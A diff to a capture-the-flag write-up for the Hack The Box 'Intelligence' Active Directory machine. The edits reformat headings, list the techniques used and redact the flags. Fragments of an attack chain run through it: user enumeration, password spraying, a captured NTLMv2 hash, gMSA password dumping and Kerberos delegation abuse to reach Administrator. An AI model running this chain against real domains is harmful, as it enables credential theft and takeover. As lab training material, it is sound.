@@ -1,4 +1,4 @@
-# INTELLIGENCE
+# Intelligence
 
 [Machine link](https://app.hackthebox.com/machines/Intelligence)
 
@@ -13,8 +13,8 @@
 | **Release Date** | 2021-07-03                                                      |
 | **Retire Date**  | 2021-11-27                                                      |
 | **IP**           | `10.129.95.154`                                                 |
-| **Techniques**   |                                                                 |
-| **Tags**         | `#windows` `#activedirectory` `#smb` `#winrm` `#adcs` `#dcsync` |
+| **Techniques**   | Date-based PDF scraping & metadata extraction (`PyPDF2`), User enum (`kerbrute`), Password spraying (`netexec`), DNS record injection (`dnstool.py`), HTTP NTLM coercion (`Responder`), NTLMv2 cracking (`hashcat`), BloodHound (`bloodhound-python`), gMSA password dump (`gMSADumper`), Constrained Delegation / S4U2 (`getST.py`), Kerberos auth (`wmiexec.py -k`) |
+| **Tags**         | `#windows` `#activedirectory` `#smb` `#dns` `#ntlm-coercion` `#responder` `#gmsa` `#delegation` `#kerberos` |
 
 ---
 
@@ -59,7 +59,7 @@ Service Info: Host: DC; OS: Windows; CPE: cpe:/o:microsoft:windows
 10.129.95.154 intelligence.htb
 ```
 
-## Task 1
+### Task 1
 
 **What is the domain name for the domain that Intelligence is a domain controller for?**
 
@@ -70,7 +70,7 @@ SMB         10.129.95.154   445    DC               [*] Windows 10 / Server 2019
 
 **ans:** `intelligence.htb`
 
-## Task 2
+### Task 2
 
 **What is the relative path of the directory on the website that holds PDFs with a date-based naming scheme?**
 
@@ -78,7 +78,7 @@ From the webpage we can see two download buttons
 
 **ans:** `/documents`
 
-## Task 3
+### Task 3
 
 **What is the default password for new accounts at Intelligence Corp?**
 
@@ -281,7 +281,7 @@ of locking down our service accounts.
 
 **ans:** `NewIntelligenceCorpUser9876`
 
-## Task 4
+### Task 4
 
 **What user has left their password as the default password?**
 
@@ -335,7 +335,7 @@ Version: v1.0.3 (9dad6e1) - 01/01/27 - Ronnie Flathers @ropnop
 2027/01/01 03:51:53 >  Done! Tested 30 usernames (30 valid) in 0.582 seconds
 ```
 
-I'd copy the output to a file to filter out the usernames
+I copy the output to a file to filter out the usernames:
 
 ```bash
 ❯ nvim users
@@ -412,7 +412,7 @@ SMB         10.129.95.154   445    DC               [-] intelligence.htb\travis.
 
 **ans:** `tiffany.molina`
 
-## Task 5
+### Task 5
 
 **What is the name of the SMB share that holds home directories for users on Intelligence?**
 
@@ -449,7 +449,7 @@ smb: \> ls
 
 **ans:** `users`
 
-## User Flag
+### Task 6: User Flag
 
 **Submit the flag located on the Tiffany.Molina user's desktop.**
 
@@ -497,10 +497,10 @@ smb: \Tiffany.Molina\Desktop\> get user.txt
 getting file \Tiffany.Molina\Desktop\user.txt of size 34 as user.txt (0.1 KiloBytes/sec) (average 0.1 KiloBytes/sec)
 smb: \Tiffany.Molina\Desktop\> exit
 ❯ cat user.txt
-01444ed6d3709e81c1b71973f416723b
+0144…723b
 ```
 
-## Task 7
+### Task 7
 
 **What is the name of the PowerShell script in the SMB Share that Tiffany.Molina can access and contains a comment saying that it runs every 5 minutes?**
 
@@ -532,7 +532,7 @@ Send-MailMessage -From 'Ted Graves <Ted.Graves@intelligence.htb>' -To 'Ted Grave
 
 **ans:** `downdetector.ps1`
 
-## Task 8
+### Task 8
 
 **What is the Ted.Graves user's password?**
 
@@ -565,7 +565,7 @@ TED.GRAVES::intelligence:795ed731100fa3bf:ec36e05d2f850c3191b90ce10efbd308:01010
 
 **ans:** `Mr.Teddy`
 
-## Task 9
+### Task 9
 
 **What permissions does the itsupport group have over the svc_int user?**
 
@@ -623,11 +623,11 @@ I started `bloodhound` gui and uploaded the json to view the graph
 
 **ans:** `ReadGMSAPassword`
 
-## Task 10
+### Task 10
 
 **What permission does the svc_int account have over the DC?**
 
-I would use a gMSADumper tool to get the service account password hash
+I use `gMSADumper` to retrieve the gMSA password hash:
 
 ```bash
 ❯ git clone https://github.com/micahvandeusen/gMSADumper
@@ -651,9 +651,11 @@ svc_int$:aes128-cts-hmac-sha1-96:7cba57d1c518d2640ca828f19fc728ed
 
 **ans:** `AllowedToDelegate`
 
-## Root Flag
+### Root Flag
 
 **Submit the flag located on the administrator user's desktop.**
+
+Sync the clock to the DC, request a service ticket impersonating `Administrator` via S4U2self/S4U2Proxy using the `svc_int$` gMSA hash, and connect with `wmiexec.py -k`:
 
 ```bash
 ❯ sudo timedatectl set-ntp false
@@ -716,5 +718,5 @@ C:\Users\Administrator\Desktop>dir
                2 Dir(s)   5,913,649,152 bytes free
 
 C:\Users\Administrator\Desktop>type root.txt
-9eb0fa16c3ec13a1fc7a558a32ec8afa
+9eb0…8afa
 ```
